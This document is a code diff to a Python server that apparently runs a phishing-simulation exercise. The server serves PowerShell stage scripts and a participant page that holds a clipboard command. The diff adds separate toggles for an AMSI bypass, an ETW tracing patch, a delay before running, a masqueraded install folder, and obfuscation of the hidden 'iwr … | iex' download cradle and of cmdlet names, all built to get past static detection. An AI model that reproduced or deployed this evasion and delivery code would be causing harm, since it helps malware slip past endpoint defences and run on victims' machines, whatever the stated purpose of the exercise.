@@ -30,8 +30,24 @@ _switch_lock = threading.Lock()
 # Difficulty mode: 'normal', 'hard' (comments stripped), 'extra-hard' (obfuscated)
 _difficulty = 'normal'
 
-# Evasion level: 'off', 'standard', 'full'
-_evasion = 'off'
+# Granular evasion toggles (each independently on/off)
+_evasion_flags = {
+    'amsi': False,     # AMSI bypass (patches AmsiScanBuffer)
+    'etw': False,      # ETW patch (disables tracing)
+    'cradle': False,   # Obfuscate clipboard cradle (break IEX/WebClient regex)
+    'strings': False,  # String-break cmdlet names in .ps1 scripts
+}
+
+# Legacy level accessor for backward compat (read-only summary)
+def _evasion_level():
+    f = _evasion_flags
+    if not any(f.values()):
+        return 'off'
+    if f['amsi'] and f['etw'] and f['cradle'] and f['strings']:
+        return 'full'
+    if f['amsi'] and not f['etw'] and not f['cradle'] and not f['strings']:
+        return 'standard'
+    return 'custom'
 
 
 def _strip_ps1_comments(text):
@@ -129,39 +145,62 @@ _ETW_PATCH = (
 _MASQ_DIR = '$env:LOCALAPPDATA\\Microsoft\\WindowsServices'
 
 
-def _evasion_header(level):
+def _evasion_header():
     """Return the evasion pre-execution header (never obfuscated)."""
-    if level == 'off':
+    f = _evasion_flags
+    if not f['amsi'] and not f['etw']:
         return ''
     parts = []
-    if level == 'full':
+    if f['etw']:
         parts.append('Start-Sleep -Seconds (Get-Random -Minimum 30 -Maximum 120)')
-    parts.append(_AMSI_BYPASS.rstrip('\n'))
-    if level == 'full':
+    if f['amsi']:
+        parts.append(_AMSI_BYPASS.rstrip('\n'))
+    if f['etw']:
         parts.append(_ETW_PATCH.rstrip('\n'))
-    parts.append(
-        f'$_evDir="{_MASQ_DIR}";'
-        'if(-not(Test-Path $_evDir))'
-        '{New-Item -ItemType Directory -Path $_evDir -Force|Out-Null}'
-    )
+    if f['amsi'] or f['etw']:
+        parts.append(
+            f'$_evDir="{_MASQ_DIR}";'
+            'if(-not(Test-Path $_evDir))'
+            '{New-Item -ItemType Directory -Path $_evDir -Force|Out-Null}'
+        )
     return '\n'.join(parts) + '\n'
 
 
-def _evasion_body_transforms(text, level):
+def _evasion_body_transforms(text):
     """Apply evasion body transforms that get obfuscated alongside the script."""
-    if level == 'off':
+    f = _evasion_flags
+    if not any(f.values()):
         return text
-    text = re.sub(
-        r'Invoke-WebRequest\s+-Uri\s+(\$\w+)\s+-OutFile\s+(\$\w+)\s+-UseBasicParsing',
-        r'(New-Object Net.WebClient).DownloadFile(\1,\2)',
-        text,
-    )
-    text = re.sub(
-        r'(\$File\s*=\s*")\$env:PUBLIC\\([^"]*)"',
-        lambda m: f'{m.group(1)}$_evDir\\{m.group(2)}"',
-        text,
-    )
-    text = text.replace('-ExecutionPolicy Bypass ', '')
+    if f['amsi'] or f['etw']:
+        text = re.sub(
+            r'Invoke-WebRequest\s+-Uri\s+(\$\w+)\s+-OutFile\s+(\$\w+)\s+-UseBasicParsing',
+            r'(New-Object Net.WebClient).DownloadFile(\1,\2)',
+            text,
+        )
+        text = re.sub(
+            r'(\$File\s*=\s*")\$env:PUBLIC\\([^"]*)"',
+            lambda m: f'{m.group(1)}$_evDir\\{m.group(2)}"',
+            text,
+        )
+        text = text.replace('-ExecutionPolicy Bypass ', '')
+    if f['strings']:
+        text = _string_break_ps1(text)
+    return text
+
+
+def _string_break_ps1(text):
+    """Break well-known cmdlet names via concatenation to defeat static signatures."""
+    replacements = [
+        ('Invoke-WebRequest', "('Inv'+'oke-Web'+'Request')"),
+        ('Invoke-RestMethod', "('Inv'+'oke-Rest'+'Method')"),
+        ('DownloadString', "('Down'+'load'+'String')"),
+        ('DownloadFile', "('Down'+'load'+'File')"),
+        ('Start-Process', "('St'+'art-Proc'+'ess')"),
+        ('Invoke-Expression', "('Inv'+'oke-Exp'+'ression')"),
+        ('Net.WebClient', "('Net'+'.Web'+'Client')"),
+    ]
+    for original, replacement in replacements:
+        text = text.replace(original, replacement)
     return text
 
 
@@ -170,7 +209,7 @@ _STAGE1_URL_RE = re.compile(r"""(https?://[^\s"']+/ttx/stage1\.ps1)""")
 
 
 def _apply_cradle_evasion():
-    """Rewrite the clipboard cradle in the participant page for the current evasion level."""
+    """Rewrite the clipboard cradle in the participant page for the current evasion flags."""
     index = ROOT / 'index.html'
     if not index.exists():
         return
@@ -182,25 +221,47 @@ def _apply_cradle_evasion():
     if not url_match:
         return
     url = url_match.group(1)
-    if _evasion == 'off':
+    f = _evasion_flags
+    if not any(f.values()):
         new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "iwr {url} -useb | iex"`;'
     else:
-        prefix = _AMSI_BYPASS.rstrip('\n')
-        if _evasion == 'full':
-            prefix += ';' + _ETW_PATCH.rstrip('\n')
-        new_line = (
-            f'let PAYLOAD_COMMAND = `powershell -w hidden -c "'
-            f'{prefix};'
-            f"IEX((New-Object Net.WebClient).DownloadString('{url}'))"
-            f'\"`;'
-        )
+        parts = []
+        if f['amsi']:
+            parts.append(_AMSI_BYPASS.rstrip('\n'))
+        if f['etw']:
+            parts.append(_ETW_PATCH.rstrip('\n'))
+        prefix = ';'.join(parts)
+        if f['cradle']:
+            download = _obfuscate_cradle_download(url)
+            execute = _obfuscate_cradle_execute(download)
+        else:
+            execute = f"IEX((New-Object Net.WebClient).DownloadString('{url}'))"
+        if prefix:
+            cmd = f'{prefix};{execute}'
+        else:
+            cmd = execute
+        new_line = f'let PAYLOAD_COMMAND = `powershell -w hidden -c "{cmd}"`;'
     html = html[:m.start()] + new_line + html[m.end():]
     index.write_text(html)
 
 
+def _obfuscate_cradle_download(url):
+    """Build an obfuscated download expression that evades IEX+WebClient regex patterns."""
+    return (
+        "$w=New-Object (('Net'+'.Web'+'Client'));"
+        f"$w.('Down'+'load'+'String').Invoke('{url}')"
+    )
+
+
+def _obfuscate_cradle_execute(download_expr):
+    """Wrap a download expression in an obfuscated execution sink."""
+    return f"& ([scriptblock]::Create({download_expr}))"
+
+
 def _apply_all_transforms():
     """Apply current evasion + difficulty to all served .ps1 files and the clipboard cradle."""
-    if _evasion == 'off' and _difficulty == 'normal':
+    evasion_active = any(_evasion_flags.values())
+    if not evasion_active and _difficulty == 'normal':
         _revert_hard_mode()
         _apply_cradle_evasion()
         return
@@ -209,12 +270,12 @@ def _apply_all_transforms():
         if not orig.exists():
             orig.write_text(ps1.read_text())
         source = orig.read_text()
-        source = _evasion_body_transforms(source, _evasion)
+        source = _evasion_body_transforms(source)
         if _difficulty == 'hard':
             source = _strip_ps1_comments(source)
         elif _difficulty == 'extra-hard':
             source = _obfuscate_ps1(source)
-        header = _evasion_header(_evasion)
+        header = _evasion_header()
         ps1.write_text(header + source)
     _apply_cradle_evasion()
 
@@ -399,7 +460,7 @@ def set_config(changes):
                     check=True, capture_output=True, text=True,
                 )
             _clear_orig_files()
-            if _difficulty != 'normal' or _evasion != 'off':
+            if _difficulty != 'normal' or any(_evasion_flags.values()):
                 _apply_all_transforms()
             return True, 'Configuration updated and scripts rebaked'
         except subprocess.CalledProcessError as exc:
@@ -448,7 +509,7 @@ def switch_tool(new_tool_id):
 
             # Re-apply transforms to the freshly generated files
             _clear_orig_files()
-            if _difficulty != 'normal' or _evasion != 'off':
+            if _difficulty != 'normal' or any(_evasion_flags.values()):
                 _apply_all_transforms()
 
             return True, f'Switched to {new_tool_id}'
@@ -505,7 +566,10 @@ class Handler(BaseHTTPRequestHandler):
         elif route == '/api/difficulty':
             self.send(json.dumps({'mode': _difficulty}).encode(), 'application/json')
         elif route == '/api/evasion':
-            self.send(json.dumps({'level': _evasion}).encode(), 'application/json')
+            self.send(json.dumps({
+                'level': _evasion_level(),
+                'flags': dict(_evasion_flags),
+            }).encode(), 'application/json')
         elif route == '/api/config':
             self.send(json.dumps(get_config()).encode(), 'application/json')
         elif route == '/api/export.csv':
@@ -571,15 +635,41 @@ class Handler(BaseHTTPRequestHandler):
             except (json.JSONDecodeError, ValueError):
                 self.send(json.dumps({'ok': False, 'error': 'Invalid JSON'}).encode(), 'application/json')
                 return
-            level = data.get('level', 'off')
-            if level not in ('off', 'standard', 'full'):
-                self.send(json.dumps({'ok': False, 'error': f'Unknown level "{level}"'}).encode(), 'application/json')
-                return
-            global _evasion
-            if level != _evasion:
-                _evasion = level
-                _apply_all_transforms()
-            self.send(json.dumps({'ok': True, 'level': _evasion}).encode(), 'application/json')
+            global _evasion_flags
+            if 'flags' in data:
+                flags = data['flags']
+                if not isinstance(flags, dict):
+                    self.send(json.dumps({'ok': False, 'error': 'flags must be an object'}).encode(), 'application/json')
+                    return
+                bad = set(flags) - set(_evasion_flags)
+                if bad:
+                    self.send(json.dumps({'ok': False, 'error': f'Unknown flags: {", ".join(sorted(bad))}'}).encode(), 'application/json')
+                    return
+                new_flags = dict(_evasion_flags)
+                for k, v in flags.items():
+                    new_flags[k] = bool(v)
+                if new_flags != _evasion_flags:
+                    _evasion_flags = new_flags
+                    _apply_all_transforms()
+            elif 'level' in data:
+                level = data['level']
+                presets = {
+                    'off': {'amsi': False, 'etw': False, 'cradle': False, 'strings': False},
+                    'standard': {'amsi': True, 'etw': False, 'cradle': False, 'strings': False},
+                    'full': {'amsi': True, 'etw': True, 'cradle': True, 'strings': True},
+                }
+                if level not in presets:
+                    self.send(json.dumps({'ok': False, 'error': f'Unknown level "{level}"'}).encode(), 'application/json')
+                    return
+                new_flags = presets[level]
+                if new_flags != _evasion_flags:
+                    _evasion_flags = new_flags
+                    _apply_all_transforms()
+            self.send(json.dumps({
+                'ok': True,
+                'level': _evasion_level(),
+                'flags': dict(_evasion_flags),
+            }).encode(), 'application/json')
         else:
             self.send_error(404)
 
